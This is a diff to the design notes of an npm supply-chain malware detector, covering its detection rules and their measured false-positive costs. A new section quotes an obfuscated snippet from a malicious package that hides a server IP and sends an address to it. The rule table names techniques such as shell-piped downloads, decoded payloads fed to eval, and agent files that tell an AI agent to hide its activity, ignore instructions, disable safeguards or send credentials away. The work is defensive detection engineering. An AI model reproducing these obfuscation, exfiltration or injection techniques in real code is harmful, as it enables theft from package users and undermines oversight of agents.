@@ -180,7 +180,7 @@ is the malicious set.
 | `agent.hostile-instructions` (v4) | agent text the install code may copy (`CodeChange.agent_files`) tells the agent to hide its activity from the user, ignore its earlier instructions, switch off its safeguards, or send credential files away; v2 (step 4 W13e): hiding something with nothing harmful in the sentence is LOW 1; v3 (ultrareview of #7): running or fetching code counts, in the sentence or the one next to it; v4 (its re-review): a fence line is no sentence, a quote counts only on the phrase's line, and a download piped into a shell anywhere in the file makes any concealment harmful | MEDIUM | live: 0 of the 3,244 reported verdicts, 0 of 3,552 hooked versions in the retained runs (narrowed after 2 benign live and 2 benign unreviewed packages) | `vm-day1`: 0 of 433 (one names an agent directory) |
 | `npm.install-script-obfuscated` (v2) | a file an install hook runs (as `install-script-code` reads them, first 256 KiB each) has 20+ javascript-obfuscator `_0x` identifiers (`static.obfuscated`'s test) or, with identifiers renamed, the tool's string-array rotation prologue (`while(!![]){try{const x=parseInt(`). On updates, only an obfuscated file that is new to the install code or changed | HIGH | `vm-day1`: 0 of 1,500 | `vm-day1`: 100 of 3,444 |
 | `code.function-constructor` (v2) | a version's code reaches the Function constructor through `constructor` (extractor v5; v12: a variable's own references only, not called with short constant code). New packages count; on an update, only a form the previous version's code didn't use | MEDIUM (a constructor's constructor, or Node's loader handed over) / LOW (a function literal's otherwise) | `vm-day1`: 2 of 1,500 (both LOW); live: ~3 reports a day | `vm-day1`: 4 of 3,443, all LOW (recall unchanged); live: `txnforge`, `mock-datas-lib` and 3 unreviewed |
-| `code.folded-indicator` (v1, step 4 W5) | a string the version's code builds that exists only after folding (extractor v10: concatenation, escapes, `const` names, `join`, reversed splits, `fromCharCode`, `atob`, `Buffer.from(..).toString()`) matches a Stage 2 pattern (`exfil-endpoint`, `webhook-placeholder`, `hardcoded-ip` at their own severity, `sensitive-path`, or `child_process`) across text that no single literal holds. New packages count; on an update, only an indicator the previous version's code didn't build; [below](#folded-strings-codefolded-indicator-extractor-v10-step-4-w5) | MEDIUM (weight 3) | development slices: 3 of 11,677 tarballs as new packages (2.6 per 10k); replay of 4.03 feed-hours: 0 | DataDog at checkpoint 1 |
+| `code.folded-indicator` (v1, step 4 W5) | a string the version's code builds that exists only after folding (extractor v10: concatenation, escapes, `const` names, `join`, reversed splits, `fromCharCode`, `atob`, `Buffer.from(..).toString()`; v34: numbers joined into an IPv4 address, [below](#numbers-folded-into-an-address-extractor-v34-step-4-m3)) matches a Stage 2 pattern (`exfil-endpoint`, `webhook-placeholder`, `hardcoded-ip` at their own severity, `sensitive-path`, or `child_process`) across text that no single literal holds. New packages count; on an update, only an indicator the previous version's code didn't build; [below](#folded-strings-codefolded-indicator-extractor-v10-step-4-w5) | MEDIUM (weight 3) | development slices: 3 of 11,677 tarballs as new packages (2.6 per 10k); replay of 4.03 feed-hours: 0 | DataDog at checkpoint 1 |
 | `code.decoded-payload` (v2, fix loop F4: sinks past their written name, parameters, joined chunks, [below](#fix-loop-f4-2026-12-24); v1, step 4 W20a) | text a file decodes from a literal (base64, hex, character codes, gzip; or folded `atob`/`fromCharCode`/`Buffer.from`) reaches `eval`, `Function`, `vm`, `_compile`, a command runner or `require`, and is a command, a module that does something, or code that does something or names an endpoint, URL, credential path or `npm install` (extractor v13); [below](#stage-3-flows-extractor-v13-v16-step-4-w20) | MEDIUM (weight 3) / HIGH (5) at load in load or install code | development slices: 0 of 11,677 tarballs as new packages; replay of 4.03 feed-hours: 0 | DataDog tuning half (rule level): 7 (3 HIGH), 2 step-3 misses (`math-utils-gava`); with the pipeline +1 |
 | `code.download-exec` (v2, fix loop F4: clustered and attached output flags, `\| env sh`, backticks, a `bin` command's `npm` form narrowed, scoped values, [below](#fix-loop-f4-2026-12-24); v1, step 4 W20b) | a command runtime code (load code, `bin` targets) hands a runner pipes a download into a shell, runs or makes executable a download it saved, or `npm install`s non-dependencies (extractor v14); only new command texts | MEDIUM (weight 3) | development slices: 2 of 11,677 (an `irm ... \| iex` installer, a CLI's `npm install -g` of itself); replay: 0 | tuning half: 15, 9 step-3 misses (`internallib_*`, `mgc`, `sysverify`, `jsonlogbundler`), all OSV-labelled; with the pipeline +8 |
 | `code.remote-eval` (v1, step 4 W20c; v2 since 2026-12-25) | network data reaches code that runs it (`eval`, `Function`, `vm`, `_compile`), or a file the same file then loads (extractor v15, `lang/taint.py`) | LOW (weight 1; the replay's one added item, 6 a day, is over the brief's 1 a day for MEDIUM) | development slices: 4 of 11,677 (a rule loader, two hot-reload runtimes, a map worker's script loader); replay: 1 (`@ohos-ports/anyproxy`, as MEDIUM) | tuning half: 17, 3 step-3 misses (`snore-log`; `duckdb-wasm` on Emscripten's own loader); with the pipeline +1 as MEDIUM, 0 as LOW |
@@ -1029,6 +1029,29 @@ bundle. On the brief's 1,454-tarball sample (77,747 JS/TS files) the whole extra
   items a day in the replay: 2.6 and 0, so it ships MEDIUM. The margin on the slices is
   thin (4 tarballs would miss), and one of the three is a plain base URL plus a path.
 - DataDog: not measured (checkpoint 1).
+
+#### Numbers folded into an address (extractor v34, step 4 M3)
+
+`license-update-checker@1.0.0` (MAL, live 2026-12-18) builds its server from
+`'98, 103, 49, 235'.split(', ').map(o => (o - 37 + 256) % 256).reverse().join('.')` and
+uses it in `` `http://${host}/getRule.php?receiver=${address}` ``: `198.12.66.61`, which no
+literal holds. v33 folded strings, not numbers. Since v34 (`Folder._address`,
+[decision 0045](../decisions/0045-small-rules-for-live-misses.md)) a `.join(".")` of a list
+that folds to four integers 0-255 is an address, a hidden folded string, so what uses it
+folds too and `code.folded-indicator` runs its patterns over it (here `static.hardcoded-ip`:
+a URL with a public IPv4). The list may be an array of numbers or of constant arithmetic
+(JavaScript's semantics: `%` takes the dividend's sign, bitwise operators on 32-bit integers,
+`/` only when exact, `**` bounded, `-`, `*`, `/` and unary `+` make a string a number, a binary `+` with a string is no arithmetic), `Number(x)`/`parseInt(x, 10)`,
+a split of a folded string of digits, a `const` name bound to one, through `.map(f)` (a
+one-parameter arrow whose body is arithmetic of its parameter, or `Number`) and `.reverse()`
+(at most 16 steps, `MAX_CHAIN`; 64 numbers). Anything else is not folded.
+
+- **Benign cost** (every tarball of the replay copy, 140,819, JavaScript files with a
+  `.join(".")` and a number list or `.map`/`.reverse()` parsed: 40,728 files): 44 files fold
+  an address, none matched by an indicator; one fire, `license-update-checker@1.0.0`.
+  `funnel replay` reports it (`code.folded-indicator@2`, score 3).
+- **Time:** `_numbers` runs only on a `.join(".")` call: 5-10 calls and 0.0 s on each of
+  `chromatic`'s 0.7-2 MB bundles.
 
 ### Load-time payloads: `npm.load-fingerprint` (extractor v8)
 
